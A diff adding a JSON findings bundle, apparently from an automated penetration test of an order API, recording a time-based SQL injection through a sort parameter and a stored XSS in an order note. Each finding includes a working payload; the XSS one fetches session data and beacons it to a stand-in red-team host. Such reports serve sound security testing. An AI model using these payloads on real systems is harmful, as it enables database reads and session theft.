@@ -1,0 +1,102 @@
+{
+  "format": "drost.loop.findings-bundle.v1",
+  "engagement_id": "eng_2026_12_orders",
+  "attempt_id": "attempt_0001",
+  "target_id": "my-app",
+  "base_url": "https://app.example.com",
+  "extracted_at": "2026-12-17T18:00:00Z",
+  "summary": "Two findings in the order API. Both were proven against the running application.",
+  "findings": [
+    {
+      "format": "drost.loop.exploit-proof.v1",
+      "finding_id": "F-001",
+      "target_id": "my-app",
+      "base_url": "https://app.example.com",
+      "title": "SQL injection through the sort parameter of the item list",
+      "vuln_class": "sql_injection",
+      "cwe": "CWE-89",
+      "severity": "high",
+      "root_cause_notes": "The sort parameter is put into the ORDER BY clause of the item query as it arrives.",
+      "payload_carriers": [
+        {"location": "query", "name": "sort", "notes": "A column name is expected. Anything is accepted."}
+      ],
+      "exploit_sequence": [
+        {
+          "method": "GET",
+          "path": "/api/items",
+          "raw_query": "sort=name%2C(SELECT%20CASE%20WHEN%20(1%3D1)%20THEN%20pg_sleep(5)%20ELSE%200%20END)",
+          "headers": {"Accept": "application/json"},
+          "expected_status": 200
+        }
+      ],
+      "benign_controls": [
+        {"method": "GET", "path": "/api/items", "raw_query": "sort=name", "headers": {"Accept": "application/json"}, "expected_status": 200},
+        {"method": "GET", "path": "/api/items", "raw_query": "sort=price_desc", "headers": {"Accept": "application/json"}, "expected_status": 200}
+      ],
+      "impact_summary": "A visitor who is not signed in can read any table of the database, one bit at a time.",
+      "source_attempt_id": "attempt_0001",
+      "occurred_at": "2026-12-17T17:42:10Z",
+      "secret_redaction_checked": true
+    },
+    {
+      "format": "drost.loop.exploit-proof.v1",
+      "finding_id": "F-002",
+      "target_id": "my-app",
+      "base_url": "https://app.example.com",
+      "title": "Stored script in the note of an order",
+      "vuln_class": "stored_xss",
+      "cwe": "CWE-79",
+      "severity": "medium",
+      "root_cause_notes": "The note of an order is stored as it arrives and written into the order page without escaping.",
+      "payload_carriers": [
+        {"location": "body", "name": "note", "notes": "A field of the JSON body."}
+      ],
+      "exploit_sequence": [
+        {
+          "method": "POST",
+          "path": "/api/orders/",
+          "headers": {"Accept": "application/json", "Authorization": "Bearer <REDACTED_SESSION_TOKEN>"},
+          "content_type": "application/json",
+          "body": "{\"item_id\": 1041, \"quantity\": 1, \"note\": \"<img src=x onerror=fetch('/api/session').then(r=>r.text()).then(t=>navigator.sendBeacon('https://red-team.example/c',t))>\"}",
+          "expected_status": 201
+        },
+        {
+          "method": "GET",
+          "path": "/orders/latest",
+          "headers": {"Authorization": "Bearer <REDACTED_SESSION_TOKEN>"},
+          "expected_body_contains": "onerror=fetch("
+        }
+      ],
+      "benign_controls": [
+        {
+          "method": "POST",
+          "path": "/api/orders/",
+          "headers": {"Accept": "application/json", "Authorization": "Bearer <REDACTED_SESSION_TOKEN>"},
+          "content_type": "application/json",
+          "body": "{\"item_id\": 1041, \"quantity\": 2, \"note\": \"Leave at the side door, please.\"}",
+          "expected_status": 201
+        }
+      ],
+      "impact_summary": "A customer's note runs as script in the browser of whoever opens the order, staff included.",
+      "source_attempt_id": "attempt_0001",
+      "occurred_at": "2026-12-17T17:51:33Z",
+      "secret_redaction_checked": true
+    }
+  ],
+  "legitimate_use": [
+    {"method": "GET", "path": "/api/items", "raw_query": "sort=name&page=2", "expected_status": 200},
+    {
+      "method": "POST",
+      "path": "/api/orders/",
+      "headers": {"Authorization": "Bearer <REDACTED_SESSION_TOKEN>"},
+      "content_type": "application/json",
+      "body": "{\"item_id\": 7, \"quantity\": 1, \"note\": \"Gift - no invoice in the box, thanks.\"}",
+      "expected_status": 201
+    }
+  ],
+  "attack_surface": [
+    {"method": "GET", "path": "/api/items", "fields": [{"name": "sort", "in": "query"}, {"name": "page", "in": "query"}]},
+    {"method": "POST", "path": "/api/orders/", "content_types": ["application/json"], "fields": [{"name": "item_id", "in": "json"}, {"name": "quantity", "in": "json"}, {"name": "note", "in": "json"}]},
+    {"method": "PATCH", "path": "/api/orders/{id}", "content_types": ["application/json"], "fields": [{"name": "note", "in": "json"}], "note": "Writes the same note field as the POST."}
+  ]
+}
